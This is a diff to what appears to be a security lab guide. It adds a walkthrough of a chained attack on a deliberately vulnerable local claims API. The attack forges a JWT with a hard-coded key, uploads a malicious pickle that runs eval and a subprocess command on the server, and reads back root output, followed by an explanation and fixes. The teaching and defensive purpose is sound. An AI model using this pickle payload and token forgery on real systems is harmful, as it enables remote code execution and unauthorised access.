@@ -519,7 +519,7 @@ Every attack is run from the repository root, through the port-forward from Step
 | F01 A04 MD5 | Steal the hashes with F05, then crack them | **Done** |
 | F08 A06 self-approval | Bob approves his own claim | **Done** |
 | F09 A09 no audit log | Show the log after F08 | **Done** |
-| F10 A08 pickle | Upload a pickle that runs a command | *planned* |
+| F10 A08 pickle | Upload a pickle that runs a command | **Done** |
 | F11 A03 vulnerable dependency | Scan the image's packages | *planned* |
 
 #### Attack 1: SQL injection (F05)
@@ -694,6 +694,30 @@ Evidence:
 ![Terminal: Bob approves his own 1899.00 claim, Carol pays it, and the log shows three anonymous 200 OK lines](../evidence/ch-01/01-05-selfapprove.png)
 
 Why it works: `approve_claim` in `claims.py` checks the approver's role and the claim's status, and nothing else. No line of code is wrong: the rule that the approver must not be the owner (separation of duties) was never part of the design, which is why OWASP files it under A06 Insecure Design (line 87). The same function and `pay_claim` move money without recording who did it, when, or to which claim, which is A09 Security Logging and Alerting Failures (line 94). Each role check passed, and the money still moved wrongly. The fixes: a design rule that the approver is never the owner (ideally the owner's manager), and an audit record for every approval and payment, written where the people involved cannot edit it.
+
+#### Attack 9: Running code on the server (F02 + F10 + F06, a chain)
+
+The import endpoint reads an uploaded file with `pickle`. This attack needs no account: a forged finance token gets past the role check, the uploaded file runs a command on the server, and the result is read back through a claim.
+
+```bash
+kubectl --context kind-owasp-gated-release -n claims-vulnerable exec deploy/claims-api -- python -m app.seed   # reset, off camera
+FORGED=$(apps/vulnerable/.venv/bin/python -W ignore -c "import jwt; print(jwt.encode({'sub': '3', 'role': 'finance'}, 'changeme', algorithm='HS256'))")
+CMD="[{'owner_id': 2, 'amount': 0, 'description': __import__('subprocess').check_output(['id']).decode().strip()}]"
+PAYLOAD=$(python3 -c "import pickle,base64,sys; P=type('P',(),{'__reduce__':lambda s:(eval,(sys.argv[1],))}); print(base64.b64encode(pickle.dumps(P())).decode())" "$CMD")
+curl -s -X POST http://localhost:8088/claims/import -H "Authorization: Bearer $FORGED" -H "Content-Type: application/json" -d "{\"data\": \"$PAYLOAD\"}"; echo
+curl -s http://localhost:8088/claims/4 -H "Authorization: Bearer $FORGED" | python3 -m json.tool | tee docs/evidence/ch-01/01-05-rce.txt
+```
+
+What each new piece does: `CMD` is the Python the server will run. It builds a one-row claims list whose description is the output of `id`, a harmless command that prints the user a process runs as; `__import__('subprocess')` loads a module inside a single expression, because `eval` accepts only expressions. A pickle is not plain data but a small program for rebuilding an object, and one of its instructions is "call this function with these arguments". `__reduce__` is the hook that writes that instruction: here, call `eval(CMD)`. `type('P', (), {...})` makes the class in one line, `pickle.dumps` writes the instruction out, and `base64` turns it into the text the endpoint expects. The import endpoint only answers with a count, so the command writes its result into a claim, which is read back with the same forged token (F06: no ownership check).
+
+Evidence ([raw](../evidence/ch-01/01-05-rce.txt)):
+
+- The import endpoint answers `{"imported":1}`: to read the file, the server already ran the code in it.
+- Claim 4 holds the server's own output: `"description": "uid=0(root) gid=0(root) groups=0(root)"`. The command ran inside the API container, as root.
+
+![Terminal: a forged finance token uploads a pickle; claim 4 then contains uid=0(root) from the server](../evidence/ch-01/01-05-rce.png)
+
+Why it works: `import_claims` in `imports.py` (line 35) calls `pickle.loads` on data that came from the request. Loading a pickle runs the instructions inside it, so whoever can reach the endpoint chooses what the server executes. OWASP files this under A08 Software or Data Integrity Failures: the app trusts data it never verified. Three earlier flaws make it worse: the hard-coded key (F02) means no account is needed, the missing ownership check (F06) lets the result be read back, and the container runs as root (the Step 4a Dockerfile), so the code runs with full rights inside the container. The demo ran `id` only; the same route could read every secret in the environment. The fixes: never unpickle data you did not create, use a data-only format such as JSON or CSV with validated fields, and run the container as a non-root user. Chapters 3 and 4 add the scanner and the cluster policy that catch the root container.
 
 6. Add a basic pipeline that stays green anyway (*planned*)
 7. Start `VULNERABILITIES.md` (*planned*)
